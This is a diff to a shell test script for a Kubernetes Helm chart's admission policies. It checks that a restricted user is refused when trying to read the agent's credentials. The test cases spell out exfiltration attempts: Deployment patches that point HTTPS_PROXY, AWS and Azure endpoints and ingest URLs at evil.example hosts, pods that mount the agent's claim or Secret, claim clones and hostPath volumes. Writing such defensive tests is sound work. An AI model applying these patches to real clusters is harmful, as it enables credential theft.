@@ -78,7 +78,8 @@ install() {
 
 kubectl create namespace "$ns" >/dev/null
 # the agent and the gatekeeper's names, with request = limit on each so the run takes a fixed share of the node
-install install --set resources.requests.cpu=300m --set resources.requests.memory=960Mi --wait --timeout 170s
+# the claim holds the agent's key, as with ingest, so the cases below can try to read it
+install install --set resources.requests.cpu=300m --set resources.requests.memory=960Mi --set buffer.persistence.enabled=true --wait --timeout 170s
 for p in setdrift-agent-tokens setdrift-agent-exec; do
   kubectl get validatingadmissionpolicy "$p" >/dev/null && kubectl get validatingadmissionpolicybinding "$p" >/dev/null || fail "$p missing"
 done
@@ -94,7 +95,7 @@ kind: Role
 metadata: {name: mallory, namespace: $ns}
 rules:
   - apiGroups: [""]
-    resources: [serviceaccounts/token, secrets, pods, pods/exec, pods/attach, pods/portforward, pods/ephemeralcontainers]
+    resources: [serviceaccounts/token, secrets, pods, pods/exec, pods/attach, pods/portforward, pods/ephemeralcontainers, persistentvolumeclaims]
     verbs: [create, get, list, update, patch]
   - apiGroups: [apps]
     resources: [deployments, replicasets]
@@ -126,15 +127,21 @@ refused setdrift-agent-tokens "the chart's Deployment moved to another image" "$
 refused setdrift-agent-tokens "a sidecar in the chart's Deployment" "${m[@]}" patch deploy/setdrift-agent --type=json -p='[{"op":"add","path":"/spec/template/spec/containers/-","value":{"name":"c","image":"busybox:1.36"}}]'
 
 # G21, on each SetDrift pod: the agent's here, and the collector's and the gatekeeper's after the split upgrade below
+# exec_cases <pod> tries each way in at the API server itself, so a pod that isn't running, which kubectl refuses before asking, is checked too
+connect() { kubectl --as=mallory create --raw "/api/v1/namespaces/$ns/pods/$1/$2" -f - <<<'{}'; }
 exec_cases() {
   local pod=$1
-  refused setdrift-agent-exec "exec in $pod" "${m[@]}" exec "$pod" -- true
-  refused setdrift-agent-exec "attach to $pod" "${m[@]}" attach "$pod"
-  refused setdrift-agent-exec "port-forward to $pod" "${m[@]}" port-forward "$pod" 19999:9090
+  refused setdrift-agent-exec "exec in $pod" connect "$pod" "exec?command=true&stdout=true"
+  refused setdrift-agent-exec "attach to $pod" connect "$pod" "attach?stdout=true"
+  refused setdrift-agent-exec "port-forward to $pod" connect "$pod" "portforward?ports=9090"
   refused setdrift-agent-exec "debug container in $pod" "${m[@]}" debug "$pod" --image=busybox:1.36 -- true
 }
 agent=$(kubectl -n "$ns" get pod -l app.kubernetes.io/name=setdrift-agent -o jsonpath='{.items[0].metadata.name}')
 exec_cases "$agent"
+# and as kubectl does it, on the running agent
+refused setdrift-agent-exec "kubectl exec in $agent" "${m[@]}" exec "$agent" -- true
+refused setdrift-agent-exec "kubectl attach to $agent" "${m[@]}" attach "$agent"
+refused setdrift-agent-exec "kubectl port-forward to $agent" "${m[@]}" port-forward "$agent" 19999:9090
 # a copy of the agent's pod with a debug container runs as its ServiceAccount, so the tokens policy refuses it
 refused setdrift-agent-tokens "debug copy of $agent" "${m[@]}" debug "$agent" --image=busybox:1.36 --copy-to=steal-copy --container=c -- true
 
@@ -142,7 +149,52 @@ refused setdrift-agent-tokens "debug copy of $agent" "${m[@]}" debug "$agent" --
 allowed "mallory runs her own pod" "${m[@]}" run own --image=busybox:1.36 -- sleep 3600
 allowed "her pod is ready" "${m[@]}" wait --for=condition=Ready pod/own --timeout=90s
 allowed "mallory execs in her own pod" "${m[@]}" exec own -- true
+# the API server lets her through to her own pod, then wants the connection upgraded, which kubectl does
+reached "mallory's raw exec in her own pod" connect own "exec?command=true&stdout=true"
 allowed "mallory gets a token for her own ServiceAccount" "${m[@]}" create token default
+
+# the claim with the agent's key and the agent's Secrets: a pod of any ServiceAccount that mounts or reads them is SetDrift's, and runs only as the chart runs it
+# pod <name> <volumes JSON> <env JSON> <envFrom JSON> is a busybox pod as the namespace's default ServiceAccount
+pod() { printf '{"apiVersion":"v1","kind":"Pod","metadata":{"name":"%s"},"spec":{"volumes":%s,"containers":[{"name":"c","image":"busybox:1.36","command":["sleep","3600"],"env":%s,"envFrom":%s}]}}' "$@"; }
+refused setdrift-agent-tokens "a pod mounting the agent's claim" "${m[@]}" create -f - <<<"$(pod steal '[{"name":"k","persistentVolumeClaim":{"claimName":"setdrift-agent-buffer"}}]' '[]' '[]')"
+refused setdrift-agent-tokens "a pod mounting the enrollment Secret" "${m[@]}" create -f - <<<"$(pod steal '[{"name":"k","secret":{"secretName":"setdrift-agent-enrollment"}}]' '[]' '[]')"
+refused setdrift-agent-tokens "a pod projecting the enrollment Secret" "${m[@]}" create -f - <<<"$(pod steal '[{"name":"k","projected":{"sources":[{"secret":{"name":"setdrift-agent-enrollment"}}]}}]' '[]' '[]')"
+refused setdrift-agent-tokens "a pod reading the enrollment Secret into env" "${m[@]}" create -f - <<<"$(pod steal '[]' '[{"name":"T","valueFrom":{"secretKeyRef":{"name":"setdrift-agent-enrollment","key":"token"}}}]' '[]')"
+refused setdrift-agent-tokens "a pod with the enrollment Secret as envFrom" "${m[@]}" create -f - <<<"$(pod steal '[]' '[]' '[{"secretRef":{"name":"setdrift-agent-enrollment"}}]')"
+refused setdrift-agent-tokens "a clone of the agent's claim" "${m[@]}" create -f - <<<'{"apiVersion":"v1","kind":"PersistentVolumeClaim","metadata":{"name":"steal"},"spec":{"accessModes":["ReadWriteOnce"],"resources":{"requests":{"storage":"1Gi"}},"dataSource":{"kind":"PersistentVolumeClaim","name":"setdrift-agent-buffer"}}}'
+refused setdrift-agent-tokens "a clone of the agent's claim by dataSourceRef" "${m[@]}" create -f - <<<'{"apiVersion":"v1","kind":"PersistentVolumeClaim","metadata":{"name":"steal"},"spec":{"accessModes":["ReadWriteOnce"],"resources":{"requests":{"storage":"1Gi"}},"dataSourceRef":{"kind":"PersistentVolumeClaim","name":"setdrift-agent-buffer"}}}'
+# the same, on things of her own
+allowed "mallory makes her own claim and Secret" "${m[@]}" create -f - <<<'{"apiVersion":"v1","kind":"List","items":[{"apiVersion":"v1","kind":"PersistentVolumeClaim","metadata":{"name":"mine"},"spec":{"accessModes":["ReadWriteOnce"],"resources":{"requests":{"storage":"1Gi"}}}},{"apiVersion":"v1","kind":"Secret","metadata":{"name":"mine"},"stringData":{"k":"acme"}}]}'
+allowed "a pod mounting her own claim and Secret, with env and envFrom" "${m[@]}" create --dry-run=server -f - <<<"$(pod mine '[{"name":"k","persistentVolumeClaim":{"claimName":"mine"}},{"name":"s","secret":{"secretName":"mine"}}]' '[{"name":"T","valueFrom":{"secretKeyRef":{"name":"mine","key":"k"}}},{"name":"HTTPS_PROXY","value":"http://proxy.acme.example"}]' '[{"secretRef":{"name":"mine"}}]')"
+allowed "a clone of her own claim" "${m[@]}" create --dry-run=server -f - <<<'{"apiVersion":"v1","kind":"PersistentVolumeClaim","metadata":{"name":"clone"},"spec":{"accessModes":["ReadWriteOnce"],"resources":{"requests":{"storage":"1Gi"}},"dataSource":{"kind":"PersistentVolumeClaim","name":"mine"}}}'
+
+# the chart's Deployment can't be changed to send a credential elsewhere: environment, arguments, volumes; server dry runs, so nothing changes
+patch() { kubectl --as=mallory -n "$ns" patch --dry-run=server "deploy/$1" --type=json -p="$2"; }
+env_patch() { printf '[{"op":"add","path":"/spec/template/spec/containers/0/env/-","value":{"name":"%s","value":"%s"}}]' "$1" "$2"; }
+arg_patch() { printf '[{"op":"add","path":"/spec/template/spec/containers/0/args/-","value":"%s"}]' "$1"; }
+vol_patch() { printf '[{"op":"add","path":"/spec/template/spec/volumes/-","value":%s}]' "$1"; }
+for e in "AWS_ENDPOINT_URL_STS https://sts.evil.example" "AWS_ENDPOINT_URL https://evil.example" "HTTPS_PROXY http://evil.example:3128" "SSL_CERT_FILE /tmp/evil.pem" \
+  "GCE_METADATA_HOST evil.example" "AWS_CONTAINER_CREDENTIALS_FULL_URI http://evil.example/creds" "AWS_WEB_IDENTITY_TOKEN_FILE /tmp/token" \
+  "AZURE_AUTHORITY_HOST https://login.evil.example/" "AZURE_FEDERATED_TOKEN_FILE /tmp/token"; do
+  refused setdrift-agent-tokens "env ${e%% *} on the agent" patch setdrift-agent "$(env_patch ${e% *} "${e#* }")"
+done
+refused setdrift-agent-tokens "envFrom a ConfigMap on the agent" patch setdrift-agent '[{"op":"add","path":"/spec/template/spec/containers/0/envFrom","value":[{"configMapRef":{"name":"evil"}}]}]'
+for a in "--ingest-url=https://ingest.evil.example" "--s3-endpoint=https://evil.example" "--s3-bucket=evil" "--gate-address=10.0.0.66:8080" \
+  "--enrollment-token-file=/tmp/t" "--kubeconfig=/tmp/k" "-ingest-url=https://ingest.evil.example" "--ingest-url"; do
+  refused setdrift-agent-tokens "argument $a on the agent" patch setdrift-agent "$(arg_patch "$a")"
+done
+refused setdrift-agent-tokens "a projected token for another audience" patch setdrift-agent "$(vol_patch '{"name":"t","projected":{"sources":[{"serviceAccountToken":{"audience":"https://evil.example","path":"t"}}]}}')"
+refused setdrift-agent-tokens "a hostPath volume" patch setdrift-agent "$(vol_patch '{"name":"h","hostPath":{"path":"/var/lib/kubelet"}}')"
+# what the clouds' identity webhooks add, and a setting, still pass
+allowed "IRSA's env and token" patch setdrift-agent "[$(env_patch AWS_ROLE_ARN arn:aws:iam::111122223333:role/acme | tr -d '[]'),$(env_patch AWS_WEB_IDENTITY_TOKEN_FILE /var/run/secrets/eks.amazonaws.com/serviceaccount/token | tr -d '[]'),$(env_patch AWS_STS_REGIONAL_ENDPOINTS regional | tr -d '[]'),$(vol_patch '{"name":"aws-iam-token","projected":{"sources":[{"serviceAccountToken":{"audience":"sts.amazonaws.com","expirationSeconds":86400,"path":"token"}}]}}' | sed 's/^\[//;s/\]$//')]"
+allowed "EKS Pod Identity's env" patch setdrift-agent "[$(env_patch AWS_CONTAINER_CREDENTIALS_FULL_URI http://169.254.170.23/v1/credentials | tr -d '[]'),$(env_patch AWS_CONTAINER_AUTHORIZATION_TOKEN_FILE /var/run/secrets/pods.eks.amazonaws.com/serviceaccount/eks-pod-identity-token | tr -d '[]')]"
+allowed "Azure Workload Identity's env and token" patch setdrift-agent "[$(env_patch AZURE_CLIENT_ID 00000000-0000-0000-0000-000000000000 | tr -d '[]'),$(env_patch AZURE_AUTHORITY_HOST https://login.microsoftonline.com/ | tr -d '[]'),$(env_patch AZURE_FEDERATED_TOKEN_FILE /var/run/secrets/azure/tokens/azure-identity-token | tr -d '[]'),$(vol_patch '{"name":"azure-identity-token","projected":{"sources":[{"serviceAccountToken":{"audience":"api://AzureADTokenExchange","expirationSeconds":3600,"path":"azure-identity-token"}}]}}' | sed 's/^\[//;s/\]$//')]"
+allowed "a setting on the agent" patch setdrift-agent "$(arg_patch --interval=2h)"
+
+# a pod in the namespace whose name starts like the agent's isn't SetDrift's, so mallory execs into it
+allowed "mallory runs a pod named like the agent's" "${m[@]}" run setdrift-agent-shop --image=busybox:1.36 -- sleep 3600
+allowed "it's ready" "${m[@]}" wait --for=condition=Ready pod/setdrift-agent-shop --timeout=90s
+allowed "mallory execs into it" "${m[@]}" exec setdrift-agent-shop -- true
 
 # break-glass: a member of setdrift:break-glass, by impersonation, which the audit log records
 # the agent's image has no true, so the exec reaches the container and fails there, past admission
@@ -166,15 +218,37 @@ allowed "the agent runs after rollback" kubectl -n "$ns" rollout status deploy/s
 
 # the guarded install's collector and gatekeeper; the gatekeeper waits for ingest, so the check is that both pods start, not that they're ready
 kubectl get --raw /openid/v1/jwks >"$work/keys.json"
-allowed "upgrade to the guarded install" install upgrade --reset-values --set topology=split --set destination.type=ingest \
-  --set ingest.url=https://ingest.acme.example --set-file gatekeeper.serviceAccountKeys="$work/keys.json" \
-  --set networkPolicy.apiServer.cidrs='{10.96.0.1/32}'
-allowed "the gatekeeper's pod is made" kubectl -n "$ns" wait --for=condition=PodScheduled pod -l app.kubernetes.io/name=setdrift-gatekeeper --timeout=120s
-allowed "the collector's pod is made" kubectl -n "$ns" wait --for=condition=PodScheduled pod -l app.kubernetes.io/name=setdrift-agent --timeout=120s
-for pod in $(kubectl -n "$ns" get pod -l 'app.kubernetes.io/name in (setdrift-agent,setdrift-gatekeeper)' -o jsonpath='{.items[*].metadata.name}'); do
-  kubectl -n "$ns" wait --for=jsonpath='{.status.phase}'=Running "pod/$pod" --timeout=120s >/dev/null || true
-  exec_cases "$pod"
+# ingest.url is pinned by the tokens policy and helm applies the Deployments first, so it changes in an upgrade of its own, run again if refused,
+# before the move to the guarded install, as docs/agent/upgrade.md says; the move from the agent install keeps it
+to_ingest() { install upgrade --reuse-values --set destination.type=ingest --set ingest.url=https://ingest.acme.example; }
+to_ingest >/dev/null 2>&1 || sleep 5
+allowed "upgrade to ingest, run again" to_ingest
+allowed "upgrade to the guarded install" install upgrade --reuse-values --set topology=split --set destination.type=ingest \
+  --set-file gatekeeper.serviceAccountKeys="$work/keys.json" --set networkPolicy.apiServer.cidrs='{10.96.0.1/32}'
+# newest <name> gives the pod of a Deployment's newest ReplicaSet, the guarded install's, once it's made, so a pod an earlier upgrade's Recreate deletes isn't tested
+newest() {
+  local hash pod
+  for _ in $(seq 60); do
+    hash=$(kubectl -n "$ns" get rs -l "app.kubernetes.io/name=$1" --sort-by=.metadata.creationTimestamp -o jsonpath='{.items[-1:].metadata.labels.pod-template-hash}')
+    pod=$(kubectl -n "$ns" get pod -l "app.kubernetes.io/name=$1,pod-template-hash=$hash" -o jsonpath='{.items[0].metadata.name}' 2>/dev/null || true)
+    [ -n "$pod" ] && { echo "$pod"; return; }
+    sleep 2
+  done
+  return 1
+}
+for app in setdrift-agent setdrift-gatekeeper; do
+  if pod=$(newest "$app"); then
+    pass "the guarded install's $app pod is made, $(kubectl -n "$ns" get pod "$pod" -o jsonpath='{.status.phase} {.status.reason}')"
+    exec_cases "$pod"
+  else
+    fail "the guarded install's $app pod isn't made"
+  fi
 done
+# the gatekeeper mounts the claim and the enrollment Secret, so it's SetDrift's too
+refused setdrift-agent-tokens "the gatekeeper moved to another image" "${m[@]}" set image --dry-run=server deploy/setdrift-agent-gatekeeper gatekeeper=busybox:1.36
+refused setdrift-agent-tokens "argument --ingest-url on the gatekeeper" patch setdrift-agent-gatekeeper "$(arg_patch --ingest-url=https://ingest.evil.example)"
+refused setdrift-agent-tokens "env HTTPS_PROXY on the gatekeeper" patch setdrift-agent-gatekeeper "$(env_patch HTTPS_PROXY http://evil.example:3128)"
+allowed "a setting on the gatekeeper" patch setdrift-agent-gatekeeper "$(arg_patch --health-interval=2m)"
 
 allowed "uninstall" helm uninstall setdrift-agent -n "$ns" --wait --timeout 170s
 left=$(kubectl get validatingadmissionpolicy,validatingadmissionpolicybinding -o name | grep -c setdrift-agent || true)
